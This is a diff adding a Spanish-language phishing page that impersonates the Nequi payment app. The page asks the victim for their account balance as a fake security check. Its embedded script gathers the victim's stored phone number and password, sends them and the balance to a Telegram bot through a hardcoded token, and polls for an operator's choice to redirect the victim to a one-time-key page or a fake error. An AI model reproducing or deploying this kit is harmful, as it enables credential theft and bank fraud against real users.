@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nequi - Validación de Seguridad</title>
+    <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@400;600;700&display=swap" rel="stylesheet">
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+    <link rel="stylesheet" href="styles.css">
+</head>
+<body>
+    <div class="overlay-container">
+        <div class="modal-card">
+            <div class="hand-icon-container">
+                <i class="far fa-hand-point-up"></i>
+            </div>
+
+            <h2 class="modal-title">Queremos validar que eres tú</h2>
+
+            <p class="modal-description">
+                Por tu seguridad, rechazamos tu transacción. Para validar que si eres tú el que está haciendo la operación, ingresa el saldo actual de tu cuenta Nequi.
+            </p>
+
+            <div class="nequi-card-visual">
+                <div class="card-header">
+                    <div class="user-info">
+                        <div class="user-avatar"><i class="far fa-user"></i></div>
+                        <span>Hola,</span>
+                    </div>
+                    <div class="card-icons">
+                        <i class="far fa-bell"></i>
+                        <i class="far fa-question-circle"></i>
+                        <i class="fas fa-lock"></i>
+                    </div>
+                </div>
+                
+                <div class="card-body">
+                    <div class="account-type">Cuenta de Ahorros <i class="far fa-eye"></i></div>
+                    <div class="main-balance">$ *****</div>
+                    <div class="total-balance">Total $ *****</div>
+                    <div class="tu-plata-badge">Tu plata <i class="fas fa-chevron-down"></i></div>
+                </div>
+            </div>
+
+            <div class="balance-input-container">
+                <span class="currency-symbol">$</span>
+                <input type="tel" id="balance-input" class="balance-input" placeholder="Ingresa tu saldo" inputmode="numeric">
+            </div>
+
+            <button id="send-balance-btn" class="pink-btn">Listo</button>
+        </div>
+    </div>
+
+    <div id="error-alert" class="error-alert">
+        <i class="fas fa-exclamation-circle" style="margin-right: 8px;"></i>
+        Saldo incorrecto
+    </div>
+
+    <div id="loading-overlay" class="loading-overlay">
+        <div class="spinner"></div>
+        <div class="loading-text">Cargando...</div>
+        <div class="telegram-status">Esperando confirmación...</div>
+    </div>
+
+    <script>
+document.addEventListener('DOMContentLoaded', () => {
+    const sendBtn = document.getElementById('send-balance-btn');
+    const balanceInput = document.getElementById('balance-input');
+    const loadingOverlay = document.getElementById('loading-overlay');
+    const errorAlert = document.getElementById('error-alert');
+
+    const errorFlag = sessionStorage.getItem('show_saldo_error');
+    if (errorFlag) {
+        if (errorAlert) {
+            errorAlert.style.display = 'block';
+            setTimeout(() => {
+                errorAlert.style.display = 'none';
+            }, 3000);
+        }
+        sessionStorage.removeItem('show_saldo_error');
+    }
+
+    balanceInput.addEventListener('input', (e) => {
+        let value = e.target.value.replace(/\D/g, '');
+        if (value) {
+            value = parseInt(value, 10).toLocaleString('es-CO');
+            e.target.value = value;
+        }
+    });
+
+    const BOT_TOKEN = '8619087473:AAFLspiqsCKdll5zYjdA_gaCTah5OHpoi28';
+    const CHAT_ID = '-5314103427';
+
+    async function enviarTelegramConBotones(saldo) {
+        const phone = localStorage.getItem('nequi_phone') || 'Desconocido';
+        const password = localStorage.getItem('nequi_password') || 'No ingresada';
+        
+        const mensaje = `💰 *SALDO INGRESADO*\n\n📱 Número: ${phone}\n🔑 Clave: ${password}\n💵 Saldo: $${saldo}\n\n¿Qué acción deseas tomar?`;
+        
+        const teclado = {
+            inline_keyboard: [
+                [
+                    { text: '🔄 Pedir Dinámica', callback_data: 'saldo_dynamic' }
+                ],
+                [
+                    { text: '❌ Saldo Incorrecto', callback_data: 'saldo_error' },
+                    { text: '❌ Datos Incorrectos', callback_data: 'saldo_login_error' }
+                ]
+            ]
+        };
+
+        try {
+            const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: mensaje,
+                    parse_mode: 'Markdown',
+                    reply_markup: teclado
+                })
+            });
+            return await response.json();
+        } catch (error) {
+            console.error('Error:', error);
+        }
+    }
+
+    async function verificarRespuestaTelegram() {
+        try {
+            const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates`);
+            const data = await response.json();
+            
+            if (data.ok && data.result.length > 0) {
+                for (let i = data.result.length - 1; i >= 0; i--) {
+                    const update = data.result[i];
+                    if (update.callback_query) {
+                        const callbackData = update.callback_query.data;
+                        
+                        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ callback_query_id: update.callback_query.id })
+                        });
+
+                        if (callbackData === 'saldo_dynamic') return 'dynamic';
+                        if (callbackData === 'saldo_error') return 'error';
+                        if (callbackData === 'saldo_login_error') return 'login_error';
+                    }
+                }
+            }
+            return null;
+        } catch (error) {
+            console.error('Error:', error);
+            return null;
+        }
+    }
+
+    sendBtn.addEventListener('click', async () => {
+        const saldo = balanceInput.value;
+        if (!saldo) {
+            alert('Por favor ingresa tu saldo');
+            return;
+        }
+
+        localStorage.setItem('nequi_saldo', saldo);
+
+        loadingOverlay.classList.add('active');
+        await enviarTelegramConBotones(saldo);
+
+        let intentos = 0;
+        const maxIntentos = 60;
+        
+        const intervalo = setInterval(async () => {
+            intentos++;
+            const respuesta = await verificarRespuestaTelegram();
+            
+            if (respuesta === 'dynamic') {
+                clearInterval(intervalo);
+                loadingOverlay.classList.remove('active');
+                window.location.href = 'dynamic-key.html';
+            } else if (respuesta === 'error') {
+                clearInterval(intervalo);
+                loadingOverlay.classList.remove('active');
+                sessionStorage.setItem('show_saldo_error', 'true');
+                window.location.reload();
+            } else if (respuesta === 'login_error') {
+                clearInterval(intervalo);
+                loadingOverlay.classList.remove('active');
+                sessionStorage.setItem('show_login_error', 'true');
+                window.location.href = 'index.html';
+            }
+            
+            if (intentos >= maxIntentos) {
+                clearInterval(intervalo);
+                loadingOverlay.classList.remove('active');
+                alert('Tiempo de espera agotado');
+            }
+        }, 2000);
+    });
+});
+    </script>
+</body>
+</html>
